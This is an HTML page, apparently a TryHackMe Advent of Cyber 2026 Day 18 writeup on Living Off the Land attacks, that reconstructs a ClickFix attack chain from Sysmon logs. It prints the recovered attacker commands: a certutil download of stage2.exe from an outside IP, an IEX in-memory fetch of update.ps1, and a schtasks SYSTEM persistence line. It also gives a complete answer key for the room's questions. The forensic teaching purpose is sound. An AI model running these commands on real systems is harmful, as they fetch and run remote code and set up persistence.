@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Homemade — THM AoC 2026 Day 18 Writeup</title>
+<meta name="description" content="Learn what Living Off the Land (LOTL) attacks are, then help McSkidy investigate an attacker abusing it to stay under the radar.">
+<meta name="theme-color" content="#f2f1ee" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0b0b0c" media="(prefers-color-scheme: dark)">
+<link rel="shortcut icon" href="../res/web_icon.png">
+<script>
+(function(){ try{ var t=localStorage.getItem('rc-theme'); if(t==='light'||t==='dark') document.documentElement.dataset.theme=t; }catch(e){} })();
+</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Archivo:ital,wdth,wght@0,62..125,100..900&family=Geist+Mono:wght@400;500;700&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../CSS/rc-design.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to writeup</a>
+
+<header class="hdr" role="banner">
+  <div class="hdr-in">
+    <div class="hdr-left">
+      <a class="brand-cell" href="../index.html" aria-label="Remote Coders Home">
+        <svg viewBox="0 0 34 24" height="22" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5l8 7-8 7"/><line x1="17" y1="19" x2="29" y2="19"/></svg>
+        <span class="hud">Remote Coders</span>
+      </a>
+      <nav class="mainnav" aria-label="Primary">
+        <ul>
+          <li><a class="navlink" href="../index.html"><span>Home</span></a></li>
+          <li><a class="navlink" href="../aoc2026.html"><span>AoC 2026</span></a></li>
+          <li><a class="navlink" href="../CTFs.html"><span>CTFs</span></a></li>
+          <li><a class="navlink" href="#lotl"><span>LOTL &amp; ClickFix</span></a></li>
+          <li><a class="navlink" href="#walkthrough"><span>Sysmon Chain</span></a></li>
+          <li class="sep"><a class="navlink active" href="#answers"><span>Answers</span></a></li>
+        </ul>
+      </nav>
+    </div>
+    <div class="hdr-right">
+      <div class="right-cluster">
+        <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/livingofftheland-aoc2026-c6bd7rx4o6" target="_blank" rel="noopener">Open THM Room ↗</a>
+      </div>
+      <button class="iconcell theme-btn" aria-label="Toggle color theme"></button>
+      <button class="iconcell cell-burger" id="menuBtn" aria-label="Open main menu" aria-expanded="false" aria-controls="mmenu">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M4 5h16"/><path d="M4 12h16"/><path d="M4 19h16"/></svg>
+      </button>
+    </div>
+  </div>
+</header>
+
+<div class="mmenu" id="mmenu" hidden>
+  <nav aria-label="Mobile">
+    <a class="mlink" href="../index.html">Home</a>
+    <a class="mlink" href="../aoc2026.html">AoC 2026 Hub</a>
+    <a class="mlink" href="../CTFs.html">CTFs</a>
+    <a class="mlink" href="#lotl">LOTL &amp; ClickFix</a>
+    <a class="mlink" href="#walkthrough">Sysmon Chain</a>
+    <a class="mlink" href="#answers"><span class="chip">Answers</span></a>
+  </nav>
+  <div class="mmenu-spacer"></div>
+  <a class="mmenu-cta" href="https://tryhackme.com/room/livingofftheland-aoc2026-c6bd7rx4o6" target="_blank" rel="noopener">Open THM Room ↗</a>
+</div>
+
+<main id="main">
+  <!-- 01 HERO -->
+  <section id="top">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>Living Off the Land &amp; Sysmon</p>
+          <p class="hud faint rhs">TryHackMe AoC 2026 · Day 18 Writeup · Difficulty: Medium</p>
+        </div>
+      </div>
+
+      <div class="hero-center">
+        <div class="hero-banner" aria-hidden="true">
+          <img src="https://cdn-images.tryhackme.com/room-icons/66a0fc10eedec6c761912ac0-1795194504216" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
+        </div>
+        <div class="app-badge" data-reveal>
+          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/68dac5d6d4d4f23175b3296f-1795782885758" alt="TryHackMe AoC 2026 Day 18 Homemade Room Icon" loading="eager" decoding="async" referrerpolicy="no-referrer">
+          <div class="app-name-row">
+            <span class="num-pill">18</span>
+            <span class="app-wordmark">Home<span>made</span></span>
+            <span class="diff-badge diff-medium"><span class="diff-bars" aria-hidden="true"><i></i><i></i><i></i></span>Medium</span>
+          </div>
+        </div>
+
+        <h1 data-reveal>Home<span class="app-hl">made</span>.</h1>
+        <p class="hero-sub" data-reveal>
+          Learn what Living Off the Land (LOTL) attacks are, then help McSkidy investigate an attacker abusing it to stay under the radar.
+        </p>
+
+        <div class="hero-actions" data-reveal>
+          <div class="btnrow">
+            <a class="btn btn-primary" href="#walkthrough">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 17V3"/><path d="m6 11 6 6 6-6"/><path d="M19 21H5"/></svg>
+              Read Walkthrough
+            </a>
+            <button class="btn btn-outline" type="button" data-copy-val="C:\Windows\stage2.exe">Copy Stage2 Path</button>
+            <a class="btn btn-outline" href="https://tryhackme.com/room/livingofftheland-aoc2026-c6bd7rx4o6" target="_blank" rel="noopener">TryHackMe Room ↗</a>
+          </div>
+          <p class="hud faint">Difficulty: Medium &middot; Task 1–5 &middot; LOLBins &middot; Sysmon .evtx &middot; 8 Questions Solved</p>
+        </div>
+      </div>
+
+      <!-- Showcase Frame -->
+      <figure class="showcase">
+        <div class="showcase-bar">
+          <figcaption class="hud faint">Three-Stage LOTL Attack Chain on WAREVILLE-DSKTP-007</figcaption>
+          <p class="hud faint">AoC 2026 · Day 18</p>
+        </div>
+        <div class="showcase-stage">
+          <span aria-hidden="true" class="tick tick-in-tl"></span>
+          <span aria-hidden="true" class="tick tick-in-tr"></span>
+          <span aria-hidden="true" class="tick tick-in-bl"></span>
+          <span aria-hidden="true" class="tick tick-in-br"></span>
+          <div class="pipeline-box" style="max-width:960px;margin:0 auto;border:1px solid var(--line);background:var(--bg);padding:28px">
+            <p class="hud app-hl">Fileless Execution &rarr; LOLBin Download &rarr; Scheduled Persistence</p>
+            <div class="grid-3" style="margin-top:18px;border:1px solid var(--line)">
+              <div class="gcard" style="padding:20px">
+                <p class="hud faint">01 · ClickFix (Task 3)</p>
+                <h3 style="margin-top:8px;font-size:22px">powershell.exe</h3>
+                <p style="font-size:13px">Spawned by <code>explorer.exe</code> via Win+R, executing <code>update.ps1</code> in memory with <code>IEX</code>.</p>
+              </div>
+              <div class="gcard" style="padding:20px">
+                <p class="hud faint">02 · Stager (Task 4)</p>
+                <h3 style="margin-top:8px;font-size:22px">certutil.exe</h3>
+                <p style="font-size:13px">Abused <code>-urlcache -split -f</code> to write <code>C:\Windows\stage2.exe</code> to disk.</p>
+              </div>
+              <div class="gcard" style="padding:20px">
+                <p class="hud faint">03 · Persistence (Task 5)</p>
+                <h3 style="margin-top:8px;font-size:22px">schtasks.exe</h3>
+                <p style="font-size:13px">Registered <code>WindowsUpdateCheck</code> on logon running as <code>SYSTEM</code>.</p>
+              </div>
+            </div>
+          </div>
+        </div>
+      </figure>
+    </div>
+  </section>
+
+  <!-- 02 LOTL & CLICKFIX (Tasks 2-3) -->
+  <section id="lotl">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Tasks 2–3 · LOLBins &amp; ClickFix Execution</p>
+          <p class="hud faint rhs">LOLBAS · Sysmon Event ID 1 &amp; 3</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>Why <span class="app-hl">trusted binaries</span> bypass signature AV.</h2>
+      </div>
+
+      <div class="walk-grid">
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Task 2</span><span class="hud faint">Living Off the Land</span></div>
+          <h3>LOLBins &amp; The LOLBAS Project</h3>
+          <p>
+            Instead of dropping custom malware, attackers abuse Microsoft-signed OS tools cataloged by the <strong>LOLBAS</strong> project. Because the binaries are legitimate, detection must focus on <em>abnormal parent-child processes and arguments</em>.
+          </p>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Task 3</span><span class="hud faint">task3-logs.evtx</span></div>
+          <h3>ClickFix &rarr; Encoded PowerShell</h3>
+          <p>
+            A fake CAPTCHA copied a Base64 command into the clipboard. Running it via <code>Win + R</code> made <code>explorer.exe</code> spawn <code>powershell.exe</code>, decoding to <code>Invoke-Expression</code> (<code>IEX</code>) fetching <code>http://179.197.236.7/update.ps1</code> directly into memory.
+          </p>
+        </article>
+      </div>
+    </div>
+  </section>
+
+  <!-- 03 SYSMON INVESTIGATION WALKTHROUGH (Tasks 4-5) -->
+  <section id="walkthrough">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Tasks 4–5 · Sysmon Event Log Forensics</p>
+          <p class="hud faint rhs">task4-logs.evtx &amp; task5-logs.evtx</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>Reconstructing the <span class="app-hl">Sysmon</span> attack chain.</h2>
+      </div>
+
+      <div class="codeblock">
+        <div class="codebar">
+          <span class="hud faint">PowerShell · Querying Sysmon .evtx Logs</span>
+          <button class="copy-btn" type="button" data-copy-val="Get-WinEvent -Path &quot;$env:USERPROFILE\Desktop\task5-logs.evtx&quot; -FilterXPath &quot;*[System[EventID=1]]&quot; | Where-Object {$_.Message -match &quot;schtasks&quot;} | Format-List Message">Copy Query</button>
+        </div>
+        <pre><span class="prompt">[Task 4 · Event ID 1 &amp; 11]</span> certutil.exe Download
+CommandLine: "C:\Windows\system32\certutil.exe" <span class="prompt">-urlcache -split -f</span> http://179.197.236.7/stage2.exe C:\Windows\stage2.exe
+TargetFilename: <span class="prompt">C:\Windows\stage2.exe</span>
+
+<span class="prompt">[Task 5 · Event ID 1]</span> Scheduled Task Persistence
+Image: C:\Windows\System32\<span class="prompt">schtasks.exe</span>
+CommandLine: "C:\Windows\system32\schtasks.exe" /create /sc onlogon /tn WindowsUpdateCheck /tr C:\Windows\stage2.exe /ru <span class="prompt">SYSTEM</span> /f
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</pre>
+      </div>
+    </div>
+  </section>
+
+  <!-- 04 ANSWERS -->
+  <section id="answers">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Answers &amp; Findings</p>
+          <p class="hud faint rhs">Verified · Day 18 Complete</p>
+        </div>
+      </div>
+
+      <div class="split-cta">
+        <div class="split-panel">
+          <p class="hud app-hl">Room Complete · 8 / 8 Questions Solved · Medium</p>
+          <h3>Under the <span class="app-hl">radar</span>, caught in the logs.</h3>
+          <p>
+            Even without dropping custom tools initially, every stage left a clear Sysmon trail: <code>explorer.exe</code> &rarr; encoded <code>powershell.exe</code> &rarr; <code>certutil.exe</code> &rarr; <code>schtasks.exe</code> running as <code>SYSTEM</code>.
+          </p>
+          <ul class="check-row hud">
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Base64 Payload Decoded</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Certutil Drop Located</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Persistence Identified</li>
+          </ul>
+        </div>
+        <div class="flag-box">
+          <p class="hud">Dropped Stage 2 · Task 4</p>
+          <code class="flag-val">C:\Windows\stage2.exe</code>
+          <button class="btn" type="button" data-copy-val="C:\Windows\stage2.exe">Copy Path</button>
+        </div>
+      </div>
+
+      <div class="answers-grid">
+        <div class="acard"><div><p class="hud faint">Task 2 · Q01</p><p class="acard-q">Project that catalogs known Windows LOLBins and abuse techniques?</p></div><div class="acard-a"><span class="acard-val">LOLBAS</span><button class="copy-btn" type="button" data-copy-val="LOLBAS">Copy</button></div></div>
+        <div class="acard"><div><p class="hud faint">Task 3 · Q01</p><p class="acard-q">Which process is the parent of powershell.exe in the Sysmon log?</p></div><div class="acard-a"><span class="acard-val">explorer.exe</span><button class="copy-btn" type="button" data-copy-val="explorer.exe">Copy</button></div></div>
+        <div class="acard"><div><p class="hud faint">Task 3 · Q02</p><p class="acard-q">After decoding the Base64 command, what URL does it download from?</p></div><div class="acard-a"><span class="acard-val">http://179.197.236.7/update.ps1</span><button class="copy-btn" type="button" data-copy-val="http://179.197.236.7/update.ps1">Copy</button></div></div>
+        <div class="acard"><div><p class="hud faint">Task 3 · Q03</p><p class="acard-q">PowerShell command used to run the downloaded script in memory?</p></div><div class="acard-a"><span class="acard-val">Invoke-Expression</span><button class="copy-btn" type="button" data-copy-val="Invoke-Expression">Copy</button></div></div>
+        <div class="acard"><div><p class="hud faint">Task 4 · Q01</p><p class="acard-q">What certutil flag combination is abused to download a file?</p></div><div class="acard-a"><span class="acard-val">-urlcache -split -f</span><button class="copy-btn" type="button" data-copy-val="-urlcache -split -f">Copy</button></div></div>
+        <div class="acard"><div><p class="hud faint">Task 4 · Q02</p><p class="acard-q">Where is the file written to disk as a result of the command?</p></div><div class="acard-a"><span class="acard-val">C:\Windows\stage2.exe</span><button class="copy-btn" type="button" data-copy-val="C:\Windows\stage2.exe">Copy</button></div></div>
+        <div class="acard"><div><p class="hud faint">Task 5 · Q01</p><p class="acard-q">What native Windows utility establishes persistence in this stage?</p></div><div class="acard-a"><span class="acard-val">schtasks.exe</span><button class="copy-btn" type="button" data-copy-val="schtasks.exe">Copy</button></div></div>
+        <div class="acard"><div><p class="hud faint">Task 5 · Q02</p><p class="acard-q">What user context does the scheduled task run as?</p></div><div class="acard-a"><span class="acard-val">SYSTEM</span><button class="copy-btn" type="button" data-copy-val="SYSTEM">Copy</button></div></div>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer>
+  <div class="frame">
+    <div class="fbottom">
+      <p class="hud faint">TryHackMe Advent of Cyber 2026 — Day 18 Writeup</p>
+      <p class="hud faint"><a href="../aoc2026.html">&larr; AoC 2026 Hub</a> · <a href="../tryhackme.html">THM Walkthroughs</a></p>
+    </div>
+  </div>
+</footer>
+
+<script defer src="../js/rc-ui.js"></script>
+</body>
+</html>
